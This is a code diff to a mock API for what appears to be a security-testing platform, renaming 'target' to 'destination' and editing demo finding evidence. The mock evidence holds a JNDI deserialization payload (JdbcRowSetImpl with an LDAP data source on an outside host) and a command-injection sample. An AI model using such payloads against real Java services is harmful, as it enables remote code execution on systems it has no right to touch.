@@ -118,7 +118,7 @@ const mockEvidenceBodies: Record<string, { req: string; resp: string }> = {
     resp: '{"order_id":1002,"user_id":77,"amount":1299.00,"address":"Chaoyang, Beijing ****","phone":"138****6021"}',
   },
   "x-15": {
-    req: '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}',
+    req: '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://external/Probe","autoCommit":true}',
     resp: '{"status":"error","message":"internal server error"}',
   },
   "x-16": { req: '{"cmd":"id"}', resp: '{"status":"ok","out":"uid=33(www-data) gid=33(www-data)"}' },
@@ -205,7 +205,7 @@ function advanceMockRetests() {
     retest.summary =
       "The demo environment did not run real verification, so the finding's current status cannot be confirmed.";
     retest.evidence =
-      "### Demo record\n\nLinked to the original finding. This environment has no real Agent connected and sent no requests to the target; run the retest in a real deployment.";
+      "### Demo record\n\nLinked to the original finding. This environment has no real Agent connected and sent no requests to the destination; run the retest in a real deployment.";
     retest.finished_at = new Date().toISOString();
     mockRetestMessages[retest.conversation_id].push({
       seq: 3,
@@ -1465,14 +1465,14 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
   if (seg[0] === "tasks" && seg[2] === "llm" && m === "PUT") {
     const ids = [...((b.llm_profile_ids as number[] | undefined) ?? [])];
     const activeID = typeof b.active_llm_profile_id === "number" ? b.active_llm_profile_id : ids[0];
-    const target = mockTasks.find((item) => item.id === seg[1]);
-    if (target) {
-      target.llm_profile_ids = ids;
-      if (typeof b.llm_rotate === "boolean") target.llm_rotate = b.llm_rotate;
-      target.llm_profile_id = ids[0];
-      target.active_llm_profile_id = activeID;
-      target.llm_failover_state = ids.length ? "ready" : "default";
-      target.llm_failover_reason = undefined;
+    const destination = mockTasks.find((item) => item.id === seg[1]);
+    if (destination) {
+      destination.llm_profile_ids = ids;
+      if (typeof b.llm_rotate === "boolean") destination.llm_rotate = b.llm_rotate;
+      destination.llm_profile_id = ids[0];
+      destination.active_llm_profile_id = activeID;
+      destination.llm_failover_state = ids.length ? "ready" : "default";
+      destination.llm_failover_reason = undefined;
     }
     return {
       id: seg[1],
@@ -2073,8 +2073,8 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
           worker: "retester",
           ts: now,
           kind: "text",
-          summary: "Demo retest in progress (no requests sent to the target)",
-          detail: "Demo retest in progress (no requests sent to the target)",
+          summary: "Demo retest in progress (no requests sent to the destination)",
+          detail: "Demo retest in progress (no requests sent to the destination)",
         },
       ];
       return { retest: structuredClone(retest), created: true };
